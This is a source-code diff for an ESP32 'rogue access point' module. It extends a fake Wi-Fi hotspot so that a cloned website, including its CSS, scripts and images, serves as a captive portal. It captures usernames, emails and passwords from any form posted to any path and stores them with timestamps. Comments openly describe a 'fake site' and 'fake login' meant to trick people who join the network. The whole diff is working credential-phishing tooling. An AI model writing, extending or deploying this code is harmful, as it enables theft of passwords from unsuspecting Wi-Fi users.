@@ -1,6 +1,10 @@
 #include "rogue_ap.h"
 
+#include <cstdio>
+#include <cstdlib>
 #include <cstring>
+#include <strings.h>
+#include <sys/stat.h>
 
 #include "esp_event.h"
 #include "esp_http_server.h"
@@ -8,6 +12,7 @@
 #include "esp_netif.h"
 #include "esp_timer.h"
 #include "esp_wifi.h"
+#include "flashfs.h"
 #include "freertos/FreeRTOS.h"
 #include "freertos/task.h"
 #include "lwip/sockets.h"
@@ -21,6 +26,7 @@ static const char *TAG = "rogue";
 
 static bool s_running;
 static char s_ssid[33];
+static char s_portal_dir[160]; /* "" = built-in login page */
 static esp_netif_t *s_ap_netif;
 static httpd_handle_t s_httpd;
 static TaskHandle_t s_dns_task;
@@ -127,9 +133,65 @@ static void field(const char *body, const char *key, char *out, size_t len)
     url_decode(out);
 }
 
+/* content type from a file's extension, so the fake site's CSS/JS/images load */
+static const char *mime_for(const char *path)
+{
+    const char *dot = strrchr(path, '.');
+    if (!dot) return "text/html";
+    if (!strcasecmp(dot, ".html") || !strcasecmp(dot, ".htm")) return "text/html";
+    if (!strcasecmp(dot, ".css")) return "text/css";
+    if (!strcasecmp(dot, ".js") || !strcasecmp(dot, ".mjs")) return "application/javascript";
+    if (!strcasecmp(dot, ".json")) return "application/json";
+    if (!strcasecmp(dot, ".png")) return "image/png";
+    if (!strcasecmp(dot, ".jpg") || !strcasecmp(dot, ".jpeg")) return "image/jpeg";
+    if (!strcasecmp(dot, ".gif")) return "image/gif";
+    if (!strcasecmp(dot, ".svg")) return "image/svg+xml";
+    if (!strcasecmp(dot, ".ico")) return "image/x-icon";
+    if (!strcasecmp(dot, ".webp")) return "image/webp";
+    if (!strcasecmp(dot, ".woff2")) return "font/woff2";
+    if (!strcasecmp(dot, ".woff")) return "font/woff";
+    if (!strcasecmp(dot, ".txt")) return "text/plain";
+    return "application/octet-stream";
+}
+
+/* Stream a file from the portal directory; returns false if it can't be opened. */
+static bool serve_file(httpd_req_t *req, const char *path)
+{
+    FILE *f = fopen(path, "rb");
+    if (!f) return false;
+    char *buf = (char *)malloc(2048);
+    if (!buf) { fclose(f); return false; }
+    httpd_resp_set_type(req, mime_for(path));
+    size_t r;
+    while ((r = fread(buf, 1, 2048, f)) > 0) {
+        if (httpd_resp_send_chunk(req, buf, r) != ESP_OK) break; /* client gone */
+    }
+    free(buf);
+    fclose(f);
+    httpd_resp_send_chunk(req, nullptr, 0);
+    return true;
+}
+
 static esp_err_t portal_get(httpd_req_t *req)
 {
     s_http_hits++;
+    if (s_portal_dir[0]) {
+        /* map the request path to a file under the portal dir */
+        char rel[180];
+        strlcpy(rel, req->uri, sizeof(rel));
+        char *q = strchr(rel, '?');
+        if (q) *q = 0;                                  /* drop any query string */
+        if (!rel[0] || !strcmp(rel, "/")) strlcpy(rel, "/index.html", sizeof(rel));
+        char full[360];
+        if (!strstr(rel, "..")) {                       /* no path escape */
+            snprintf(full, sizeof(full), "%s%s", s_portal_dir, rel);
+            if (serve_file(req, full)) return ESP_OK;
+        }
+        /* unknown path (captive-portal probe, deep link): fall back to the site's
+           front page so the fake login still shows up */
+        snprintf(full, sizeof(full), "%s/index.html", s_portal_dir);
+        if (serve_file(req, full)) return ESP_OK;
+    }
     httpd_resp_set_type(req, "text/html");
     httpd_resp_send(req, PORTAL_HTML, HTTPD_RESP_USE_STRLEN);
     return ESP_OK;
@@ -137,7 +199,7 @@ static esp_err_t portal_get(httpd_req_t *req)
 
 static esp_err_t portal_login(httpd_req_t *req)
 {
-    char body[256] = {};
+    char body[512] = {};
     int total = req->content_len < (int)sizeof(body) - 1 ? req->content_len : (int)sizeof(body) - 1;
     int got = 0;
     while (got < total) {
@@ -148,8 +210,14 @@ static esp_err_t portal_login(httpd_req_t *req)
     body[got] = 0;
 
     rogue_cred_t c = {};
+    /* try the common field names a hand-made or copied login form might use */
     field(body, "user", c.user, sizeof(c.user));
+    if (!c.user[0]) field(body, "username", c.user, sizeof(c.user));
+    if (!c.user[0]) field(body, "email", c.user, sizeof(c.user));
+    if (!c.user[0]) field(body, "login", c.user, sizeof(c.user));
     field(body, "pass", c.pass, sizeof(c.pass));
+    if (!c.pass[0]) field(body, "password", c.pass, sizeof(c.pass));
+    if (!c.pass[0]) field(body, "passwd", c.pass, sizeof(c.pass));
     c.t_ms = (uint32_t)(esp_timer_get_time() / 1000);
     if (c.user[0] || c.pass[0]) {
         taskENTER_CRITICAL(&s_lock);
@@ -180,7 +248,8 @@ static httpd_handle_t start_portal(void)
     httpd_handle_t h = nullptr;
     if (httpd_start(&h, &cfg) != ESP_OK) return nullptr;
 
-    httpd_uri_t login = {.uri = "/login", .method = HTTP_POST, .handler = portal_login, .user_ctx = nullptr};
+    /* capture any POST (a copied login form may post to /login, /, /submit, ...) */
+    httpd_uri_t login = {.uri = "/*", .method = HTTP_POST, .handler = portal_login, .user_ctx = nullptr};
     httpd_register_uri_handler(h, &login);
     httpd_uri_t any = {.uri = "/*", .method = HTTP_GET, .handler = portal_get, .user_ctx = nullptr};
     httpd_register_uri_handler(h, &any);
@@ -189,12 +258,27 @@ static httpd_handle_t start_portal(void)
 
 /* ---------------- lifecycle ---------------- */
 
-bool rogue_ap_start(const char *ssid)
+bool rogue_ap_start(const char *ssid, const char *portal_dir)
 {
     if (s_running) return false;
     if (repeater_running()) repeater_stop();
     if (web_server_running()) web_server_stop();
     wifi_mgr_disconnect();
+
+    /* Resolve the portal source: only use it if it actually holds an index.html,
+       otherwise fall back to the built-in login page so the AP always serves
+       something. Mount internal flash on demand when it's the source. */
+    s_portal_dir[0] = 0;
+    if (portal_dir && portal_dir[0]) {
+        if (!strncmp(portal_dir, FLASHFS_MOUNT, strlen(FLASHFS_MOUNT))) flashfs_mount();
+        char idx[200];
+        snprintf(idx, sizeof(idx), "%s/index.html", portal_dir);
+        struct stat st;
+        if (stat(idx, &st) == 0 && S_ISREG(st.st_mode))
+            strlcpy(s_portal_dir, portal_dir, sizeof(s_portal_dir));
+        else
+            ESP_LOGW(TAG, "portal dir '%s' has no index.html - using built-in page", portal_dir);
+    }
 
     strncpy(s_ssid, ssid && ssid[0] ? ssid : "Free WiFi", sizeof(s_ssid) - 1);
     s_dns_hits = 0;
@@ -248,6 +332,7 @@ void rogue_ap_status(rogue_status_t *out)
     memset(out, 0, sizeof(*out));
     out->running = s_running;
     snprintf(out->ssid, sizeof(out->ssid), "%s", s_ssid);
+    snprintf(out->portal, sizeof(out->portal), "%s", s_portal_dir);
     out->dns_hits = s_dns_hits;
     out->http_hits = s_http_hits;
     out->cred_count = s_cred_count;
